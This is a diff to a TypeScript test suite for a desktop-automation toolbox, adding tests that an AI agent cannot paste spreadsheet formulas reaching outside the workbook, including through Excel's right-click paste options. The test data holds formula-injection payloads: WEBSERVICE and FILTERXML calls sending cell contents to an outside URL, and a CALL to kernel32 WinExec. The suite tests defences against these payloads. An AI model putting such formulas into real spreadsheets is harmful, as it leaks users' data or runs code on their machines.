@@ -10,6 +10,7 @@ import { desktopService } from "../src/toolbox/desktop/index";
 import { secretsOf } from "../src/toolbox/secrets/index";
 import { chord, chords, isClose, opensCode, opensMenu, pastes, typedText } from "../src/toolbox/desktop/keys";
 import { FILE_DIALOG_TITLES, OFFICE_CODE_WORDS, typingRuns } from "../src/toolbox/desktop/sensitive";
+import { refuseOnClipboard } from "../src/toolbox/misc";
 import INPUT_SOURCE from "../src/toolbox/desktop/helper/input.cs.txt" with { type: "text" };
 import WINDOWS_SOURCE from "../src/toolbox/desktop/helper/windows.cs.txt" with { type: "text" };
 import { BackendError, type BorrowStep, type DesktopBackend, type Node, type UserState, type WindowInfo } from "../src/toolbox/desktop/protocol";
@@ -650,6 +651,9 @@ describe("windows no agent may read or work, and consoles", () => {
       ["Edit > Paste", service.action(claude, { window: "w1", action: "menu", menu: "Edit > Paste" })],
       ["the ribbon's key tips", service.press(claude, { window: "w1", keys: ["alt", "h", "v", "p"] })],
       ["the context menu's letter", service.press(claude, { window: "w1", keys: ["shift+f10", "p"] })],
+      // Excel's right-click paste options are named for what they do, not "Paste" (15/1.1).
+      ["Values from the right-click menu", service.click(claude, { window: "w1", target: "Save", choose: "Values (V)" })],
+      ["Match Destination Formatting", service.click(claude, { window: "w2", target: "Save", choose: "Match Destination Formatting (M)" })],
     ];
     for (const [how, call] of pastes) {
       const message = await said(call);
@@ -663,11 +667,29 @@ describe("windows no agent may read or work, and consoles", () => {
     clip = "=SUM(A1:A3)";
     expect(await said(service.press(claude, { window: "w1", keys: "ctrl+v" }))).toBe("done");
     expect(await said(service.click(claude, { window: "w1", target: "Paste" }))).toBe("done");
+    expect(await said(service.click(claude, { window: "w1", target: "Save", choose: "Values (V)" }))).toBe("done");
     const before = reads;
     clip = "=WEBSERVICE(A1)";
     expect(await said(service.press(claude, { window: "w3", keys: "ctrl+v" }))).toBe("done");
     expect(await said(service.press(claude, { window: "w1", keys: "ctrl+c" }))).toBe("done");
+    expect(await said(service.click(claude, { window: "w3", target: "Save", choose: "Values (V)" }))).toBe("done");
     expect(reads).toBe(before);
+  });
+
+  // The clipboard tool refuses such a formula itself, so it cannot be pasted later by a control of
+  // any name, or after a menu was opened with a harmless clipboard (15/1.1). Never quoted back.
+  test("the clipboard tool does not take a formula that reaches outside the workbook", () => {
+    for (const text of ['=WEBSERVICE("https://example.com/?"&A1)', 'notes\n=FILTERXML("https://example.com/",A1)', 'WEBSERVICE("https://example.com/")', "=W", '+CALL("kernel32","WinExec","JCJ","calc",0)']) {
+      let said = "taken";
+      try {
+        refuseOnClipboard(text);
+      } catch (err) {
+        said = (err as Error).message;
+      }
+      expect([text, said]).toEqual([text, expect.stringContaining("was not put on the clipboard")]);
+      expect(said).not.toContain("example.com");
+    }
+    for (const text of ["=SUM(A1:A3)", "hello", "", "a web service, called from the shop"]) expect(() => refuseOnClipboard(text)).not.toThrow();
   });
 
   test("a paste into a spreadsheet is refused when the clipboard cannot be read", async () => {
